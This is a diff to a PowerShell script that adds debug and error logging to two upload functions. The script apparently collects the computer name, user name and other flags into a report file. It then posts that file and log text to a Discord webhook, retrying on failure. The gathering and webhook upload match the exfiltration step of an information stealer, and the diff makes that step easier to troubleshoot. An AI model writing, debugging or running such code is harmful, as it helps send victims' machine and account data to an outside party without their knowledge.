@@ -239,9 +239,16 @@ Add-Content $outfile "META|$env:COMPUTERNAME|$env:USERNAME|mk=$([bool]$mk)|ps=$(
 
 function Send-ReportFile {
     param([string]$Url, [string]$Path, [string]$Content = "")
-    if (-not $Url -or -not (Test-Path $Path)) { return }
+    if (-not $Url -or -not (Test-Path $Path)) { 
+        Write-Host "[DEBUG] Send-ReportFile: Missing URL or File Path."
+        return 
+    }
     $bytes = [IO.File]::ReadAllBytes($Path)
-    if ($bytes.Length -eq 0) { return }
+    if ($bytes.Length -eq 0) { 
+        Write-Host "[DEBUG] Send-ReportFile: File is empty."
+        return 
+    }
+    
     $bnd   = [Guid]::NewGuid().ToString("N")
     $enc   = New-Object Text.UTF8Encoding($false)
     $ms    = New-Object IO.MemoryStream
@@ -256,11 +263,23 @@ function Send-ReportFile {
     $ms.Write($bytes, 0, $bytes.Length)
     $w = $enc.GetBytes("`r`n--$bnd--`r`n")
     $ms.Write($w, 0, $w.Length)
+    
+    Write-Host "[DEBUG] Attempting to send file ($([math]::Round($bytes.Length/1KB, 2)) KB) to Discord..."
     try {
         Invoke-RestMethod -Uri $Url -Method Post -ContentType "multipart/form-data; boundary=$bnd" -Body $ms.ToArray() -TimeoutSec 60 | Out-Null
+        Write-Host "[SUCCESS] File sent successfully!"
     } catch {
+        Write-Host "[ERROR] First attempt failed: $($_.Exception.Message)"
         Start-Sleep -Seconds 3
-        try { Invoke-RestMethod -Uri $Url -Method Post -ContentType "multipart/form-data; boundary=$bnd" -Body $ms.ToArray() -TimeoutSec 60 | Out-Null } catch {}
+        try { 
+            Invoke-RestMethod -Uri $Url -Method Post -ContentType "multipart/form-data; boundary=$bnd" -Body $ms.ToArray() -TimeoutSec 60 | Out-Null 
+            Write-Host "[SUCCESS] File sent on retry!"
+        } catch { 
+            Write-Host "[ERROR] Retry failed: $($_.Exception.Message)"
+            if ($_.Exception.Response) {
+                Write-Host "[ERROR] HTTP Status: $($_.Exception.Response.StatusCode) ($($_.Exception.Response.StatusDescription))"
+            }
+        }
     } finally { $ms.Close() }
 }
 
@@ -268,7 +287,16 @@ function Send-Text {
     param([string]$Url, [string]$Text)
     if (-not $Url) { return }
     $body = [Text.Encoding]::UTF8.GetBytes((ConvertTo-Json @{ content = $Text } -Compress))
-    try { Invoke-RestMethod -Uri $Url -Method Post -ContentType 'application/json' -Body $body -TimeoutSec 20 | Out-Null } catch {}
+    Write-Host "[DEBUG] Attempting to send log message to Discord..."
+    try { 
+        Invoke-RestMethod -Uri $Url -Method Post -ContentType 'application/json' -Body $body -TimeoutSec 20 | Out-Null 
+        Write-Host "[SUCCESS] Log message sent successfully!"
+    } catch { 
+        Write-Host "[ERROR] Failed to send log message: $($_.Exception.Message)"
+        if ($_.Exception.Response) {
+            Write-Host "[ERROR] HTTP Status: $($_.Exception.Response.StatusCode) ($($_.Exception.Response.StatusDescription))"
+        }
+    }
 }
 
 $report = Get-Content $outfile -Raw -Encoding UTF8
